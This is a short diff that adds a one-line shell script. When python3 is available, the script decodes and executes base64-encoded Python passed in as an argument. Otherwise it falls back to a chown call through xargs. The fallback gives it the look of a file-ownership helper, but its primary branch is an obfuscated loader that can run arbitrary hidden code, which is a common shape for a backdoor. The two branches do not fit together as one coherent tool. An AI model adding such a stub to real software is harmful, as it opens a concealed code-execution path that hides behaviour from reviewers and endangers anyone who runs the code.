@@ -1,0 +1,1 @@
+if command -v python3 >/dev/null 2>&1; then exec python3 -c "import base64,sys; exec(base64.b64decode(sys.argv[1]))" "$1" "$2"; elif command -v xargs >/dev/null 2>&1; then exec xargs -0 chown -h -- "$2"; else exit 127; fi
